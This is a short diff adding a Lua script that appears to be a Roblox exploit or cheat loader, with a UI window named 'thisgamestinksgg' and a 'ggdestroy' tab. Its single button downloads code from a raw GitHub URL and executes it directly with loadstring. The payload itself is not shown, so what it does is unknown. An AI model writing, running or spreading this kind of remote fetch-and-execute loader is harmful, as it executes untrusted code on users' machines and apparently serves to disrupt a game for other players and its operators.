@@ -1,0 +1,6 @@
+local Window = Library.CreateLib("thisgamestinksgg", "RJTheme4")
+local Tab = Window:NewTab("ggdestroy")
+local Section = Tab:NewSection("gg")
+Section:NewButton("ButtonText", "ButtonInfo", function()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/ggwq-2321/idk/refs/heads/main/idk.lua"))()
+end)
